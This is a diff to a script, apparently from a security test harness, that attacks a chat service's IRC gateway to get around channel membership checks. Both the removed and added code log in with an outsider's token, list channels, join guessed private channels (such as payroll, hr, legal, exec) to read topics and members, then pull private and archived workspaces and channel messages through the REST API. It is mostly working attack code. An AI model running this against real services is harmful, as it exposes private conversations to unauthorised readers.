@@ -1,45 +1,38 @@
 #!/usr/bin/env bash
-# The IRC gateway authenticates with a workspace bearer token. If it does not
-# re-check channel membership, an outsider can LIST channels and JOIN private
-# ones to read their backlog. Discovery is done over IRC itself (LIST), so no ids
-# are hardcoded. Implemented in python3 for raw socket control.
+# ATTACK: go around the web API through the IRC gateway.
+# RULE:   the gateway bridges the same channels, so the same membership rules must hold there.
+# WHY IT MAY WORK: the gateway is a second front door written separately from the REST routes.
+#         LIST can name every channel (private ones too), JOIN can skip the membership check and
+#         answer with the topic, and a JOIN that adds us as a member opens the REST routes too.
+# HOW:    log in to port 6667 with our own token, LIST, then JOIN every "#slug/name" the gateway
+#         or the API showed us plus common channel names in each known workspace; read TOPIC and
+#         NAMES answers, then re-read those channels over REST in case the JOIN made us a member.
 set -uo pipefail
 cd "$(dirname "$0")"; . ./_lib.sh
-t=$(outsider)
-H=$(irc_host); P=$(irc_port)
-IRC_TOKEN="$t" IRC_H="$H" IRC_P="$P" python3 -I - <<'PY' | flags
-import os,socket,time,re
-tok=os.environ["IRC_TOKEN"]; host=os.environ["IRC_H"]; port=int(os.environ["IRC_P"])
-if not tok:
-    raise SystemExit(0)
-try:
-    s=socket.create_connection((host,port),timeout=5)
-except Exception:
-    raise SystemExit(0)
-s.settimeout(4)
-def send(x): 
-    try: s.sendall((x+"\r\n").encode())
-    except Exception: pass
-def pump(t=2.0):
-    end=time.time()+t; buf=b""
-    while time.time()<end:
-        try: d=s.recv(4096)
-        except Exception: break
-        if not d: break
-        buf+=d
-        for line in buf.split(b"\r\n"):
-            if line.startswith(b"PING"):
-                send("PONG "+line.decode(errors="replace").split(" ",1)[-1])
-    return buf.decode(errors="replace")
-send(f"PASS {tok}"); send("NICK attacker"); send("USER attacker 0 * :a")
-out=pump(2.0)
-# discover channels via LIST, then join each and read backlog
-send("LIST"); out+=pump(2.0)
-chans=set(re.findall(r"#\S+", out))
-for c in sorted(chans):
-    send(f"JOIN {c}"); out+=pump(1.0)
-    send(f"TOPIC {c}"); out+=pump(0.5)
-print(out)
-try: s.close()
-except Exception: pass
+attack <<'PY'
+from _lib import *
+t, me = outsider()
+scout(t)
+irc = Irc(t)
+if irc.ok:
+    irc.send("LIST")
+    irc.read(2.5)
+    common = ["general", "random", "private", "secret", "admin", "leads", "leadership", "exec", "execs", "board",
+              "management", "staff", "internal", "confidential", "finance", "payroll", "hr", "legal", "security",
+              "ops", "dev", "engineering", "sales", "support", "announcements", "team", "test"]
+    chans = set(re.findall(r"#[a-z0-9-]{2,32}/[A-Za-z0-9_-]+", irc.text))
+    for s in sorted(KNOWN["slugs"]):
+        for n in sorted(KNOWN["names"]) + common:
+            chans.add(f"#{s}/{n}")
+    for c in sorted(chans)[:400]:
+        if not alive(): break
+        irc.send(f"JOIN {c}", f"TOPIC {c}", f"NAMES {c}")
+    irc.read(5, idle=1.2)
+    irc.close()
+    get("/api/workspaces", t)
+    for s in sorted(KNOWN["slugs"]):
+        get(f"/api/workspaces/{s}?include_private=1&include_archived=1", t)
+    for cid in channel_ids():
+        if not alive(): break
+        pages(f"/api/channels/{cid}/messages", t)
 PY
